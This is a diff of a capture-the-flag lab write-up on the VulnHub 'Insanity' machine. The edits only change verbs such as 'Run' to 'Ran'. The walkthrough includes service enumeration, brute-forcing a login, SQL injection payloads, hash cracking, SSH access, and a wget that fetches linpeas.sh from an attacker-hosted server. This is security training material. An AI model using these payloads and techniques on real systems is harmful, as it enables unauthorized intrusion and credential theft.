@@ -2,7 +2,7 @@
 
 ## Initial access
 
-Run `autorecon` to enumerate open ports and services:
+Ran `autorecon` to enumerate open ports and services:
 
 ```
 sudo autorecon 192.168.249.124
@@ -31,7 +31,7 @@ Open ports discovered:
   - `http://192.168.249.124/webmail/`
   - `http://192.168.249.124/index.php`
 
-Run `nmap` with version detection against all ports:
+Ran `nmap` with version detection against all ports:
 
 ```
 nmap -sVC -p- -v -T4 -sT --open 192.168.249.124
@@ -64,11 +64,11 @@ drwxr-xr-x    3 0        0              17 Aug 16  2020 ..
 
 The `pub` directory is empty — nothing of interest.
 
-Browse to `http://192.168.249.124/` — the page contains a mention of the email address `hello@insanityhosting.vm`.
+Browsed to `http://192.168.249.124/` — the page contains a mention of the email address `hello@insanityhosting.vm`.
 
-Browse to `http://192.168.249.124/monitoring/` — the page redirects to `http://192.168.249.124/monitoring/login.php` and requires login credentials.
+Browsed to `http://192.168.249.124/monitoring/` — the page redirects to `http://192.168.249.124/monitoring/login.php` and requires login credentials.
 
-Run `feroxbuster` on the monitoring directory:
+Ran `feroxbuster` on the monitoring directory:
 
 ```
 feroxbuster -u http://192.168.249.124/monitoring/ -w /usr/share/wordlists/seclists/Discovery/Web-Content/raft-medium-directories.txt -x php,html,txt,bak,old,conf,json,xml,cgi,pl,py -t 50 --depth 4
@@ -76,7 +76,7 @@ feroxbuster -u http://192.168.249.124/monitoring/ -w /usr/share/wordlists/seclis
 
 The scan reveals standard application directories (`images/`, `js/`, `templates/`, `assets/`, `vendor/`, `fonts/`, `templates_c/`, `css/`, `class/`, `smarty/`, `settings/`) with no interesting findings.
 
-Run `whatweb` against the monitoring application:
+Ran `whatweb` against the monitoring application:
 
 ```
 whatweb -a 3 -v http://192.168.249.124/monitoring/
@@ -84,11 +84,11 @@ whatweb -a 3 -v http://192.168.249.124/monitoring/
 
 The `login.php` page is identified as running Apache 2.4.6, Bootstrap, HTML5, jQuery 3.2.1, and PHP 7.2.33 with the title "Insanity Hosting » Monitoring".
 
-Browse to `http://192.168.249.124/data/` — the directory contains `EMPTY` and `VERSION` files, both containing the string `1.14.0`.
+Browsed to `http://192.168.249.124/data/` — the directory contains `EMPTY` and `VERSION` files, both containing the string `1.14.0`.
 
-Browse to `http://www.insanityhosting.vm/news/` — the page is powered by Bludit CMS and mentions a team leader named Otis (possible username `otis`). The email `hello@insanityhosting.vm` is also referenced.
+Browsed to `http://www.insanityhosting.vm/news/` — the page is powered by Bludit CMS and mentions a team leader named Otis (possible username `otis`). The email `hello@insanityhosting.vm` is also referenced.
 
-Run `feroxbuster` on the news directory:
+Ran `feroxbuster` on the news directory:
 
 ```
 feroxbuster -u http://www.insanityhosting.vm/news/ -w /usr/share/wordlists/seclists/Discovery/Web-Content/raft-medium-directories.txt -x php,html,txt,bak,old,conf,json,xml,cgi,pl,py -t 50 --depth 4
@@ -96,7 +96,7 @@ feroxbuster -u http://www.insanityhosting.vm/news/ -w /usr/share/wordlists/secli
 
 Results include `http://www.insanityhosting.vm/news/install.php` (Bludit is already installed), `http://www.insanityhosting.vm/news/robots.txt` (no new directories), and `http://www.insanityhosting.vm/news/admin/` (requires login).
 
-Run `whatweb` on the news page:
+Ran `whatweb` on the news page:
 
 ```
 whatweb http://www.insanityhosting.vm/news/
@@ -104,19 +104,19 @@ whatweb http://www.insanityhosting.vm/news/
 
 The CMS is confirmed as Bludit running on Apache 2.4.6 with PHP 7.2.33.
 
-Browse to `http://192.168.249.124/phpmyadmin/` — logged in as `administrator:` but phpMyAdmin 5.0.2 only contains the `information_schema` database with no useful data, suggesting this is not a privileged account.
+Browsed to `http://192.168.249.124/phpmyadmin/` — logged in as `administrator:` but phpMyAdmin 5.0.2 only contains the `information_schema` database with no useful data, suggesting this is not a privileged account.
 
-Browse to `http://192.168.249.124/phpinfo.php` — nothing of interest.
+Browsed to `http://192.168.249.124/phpinfo.php` — nothing of interest.
 
-Browse to `http://192.168.249.124/webmail/` — the page redirects to `http://192.168.249.124/webmail/src/login.php` and requires login.
+Browsed to `http://192.168.249.124/webmail/` — the page redirects to `http://192.168.249.124/webmail/src/login.php` and requires login.
 
-Browse to `http://192.168.249.124/index.php` — the response includes a "Missing version directory" notice.
+Browsed to `http://192.168.249.124/index.php` — the response includes a "Missing version directory" notice.
 
 Use Burp Suite Intruder to brute-force the monitoring application login at `http://192.168.249.124/monitoring/login.php` with the username `otis` and the wordlist `/usr/share/wordlists/rockyou.txt`. Filter the results by the `Location` HTTP header — successful logins redirect to `index.php`, while failed attempts redirect to `login.php`.
 
 The credentials `otis:123456` are obtained.
 
-Login as `otis` at `http://192.168.249.124/monitoring/` using `otis:123456`. The dashboard displays monitored servers with the message: "Below are the servers you have set to monitor. If a server is down, we will e-mail you a notification along with a report of the downtime."
+Logged in as `otis` at `http://192.168.249.124/monitoring/` using `otis:123456`. The dashboard displays monitored servers with the message: "Below are the servers you have set to monitor. If a server is down, we will e-mail you a notification along with a report of the downtime."
 
 Add a new server to monitor, pointing to an IP address with no endpoint (an empty IP address works). The application runs a monitoring check every minute and sends email reports.
 
@@ -128,7 +128,7 @@ Attempt to login at `http://www.insanityhosting.vm/news/admin/` as `otis` using 
 
 Attempt to login at `http://192.168.249.124/phpmyadmin/index.php` as `otis` using `otis:123456` — authentication fails.
 
-Login as `otis` at `http://192.168.249.124/webmail/src/login.php` using `otis:123456`. Emails are received from `monitor@lab-pg-centos7-insanityhosting-245-199.novalocal` about downed servers, containing a table with columns: ID, Host, Date Time, Status.
+Logged in as `otis` at `http://192.168.249.124/webmail/src/login.php` using `otis:123456`. Emails are received from `monitor@lab-pg-centos7-insanityhosting-245-199.novalocal` about downed servers, containing a table with columns: ID, Host, Date Time, Status.
 
 Test the server name field in the monitoring dashboard for SQL injection. Entering `' OR 1=1 -- ` produces output but the string is escaped with double-quotations:
 
@@ -138,7 +138,7 @@ Test the server name field in the monitoring dashboard for SQL injection. Enteri
 
 Entering `" OR 1=1 -- ` bypasses the escaping and reveals all server entries in the database, confirming a UNION-based SQL injection vulnerability.
 
-Perform further SQL injection enumeration using the `" UNION SELECT ... -- ` payload:
+Performed further SQL injection enumeration using the `" UNION SELECT ... -- ` payload:
 
 ```
 # Get SQL version
@@ -207,7 +207,7 @@ hashcat -m 300 hash2.txt /usr/share/wordlists/rockyou.txt
 
 The hash for `elliot` is cracked: `elliot:elliot123`. The root MySQL hash cannot be cracked.
 
-Login through SSH as `elliot`:
+Logged in through SSH as `elliot`:
 
 ```
 ssh elliot@192.168.249.124
@@ -261,7 +261,7 @@ Credit: [RicePancakes — VulnHub Insanity 1](https://catsandpancakes.github.io/
 
 ## Privilege escalation
 
-Upload `linpeas.sh` to the target. On the attacking machine, start a Python HTTP server:
+Uploaded `linpeas.sh` to the target. On the attacking machine, start a Python HTTP server:
 
 ```
 # Host
@@ -277,7 +277,7 @@ www-data@lab-pg-centos7-insanityhosting-245-199:/tmp$ which wget
 www-data@lab-pg-centos7-insanityhosting-245-199:/tmp$ wget http://192.168.45.189:9001/linpeas.sh
 ```
 
-Run `linpeas.sh` to enumerate privilege escalation vectors:
+Ran `linpeas.sh` to enumerate privilege escalation vectors:
 
 ```
 www-data@lab-pg-centos7-insanityhosting-245-199:/tmp$ chmod +x linpeas.sh
